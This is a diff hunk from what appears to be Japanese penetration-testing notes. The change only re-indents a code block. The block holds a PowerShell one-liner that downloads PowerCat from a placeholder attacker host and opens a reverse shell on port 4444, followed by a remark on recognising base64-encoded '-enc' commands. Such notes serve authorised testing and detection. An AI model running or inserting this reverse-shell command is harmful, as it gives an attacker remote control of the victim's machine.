@@ -81,9 +81,9 @@ End Sub
 ```
 
 * **PowerCatによるリバースシェル拡張**: Base64エンコードされたPowerShellダウンロードクレードルを用いて、PowerCatをダウンロードしリバースシェルを起動させます。
-```powershell
-IEX(New-Object System.Net.WebClient).DownloadString('http://<Attacker.IP>/powercat.ps1');powercat -c <Attacker.IP> -p 4444 -e powershell
-```
+  ```powershell
+  IEX(New-Object System.Net.WebClient).DownloadString('http://<Attacker.IP>/powercat.ps1');powercat -c <Attacker.IP> -p 4444 -e powershell
+  ```
   - `powershell.exe -enc` はUTF-16LEでエンコードされた文字列を前提。各文字の後ろにnullバイト（\x00）が入るため、base64化した結果"A"が繰り返し現れるパターンになるのが特徴。
   - Kali上でpwshを使用  
   ```powershell
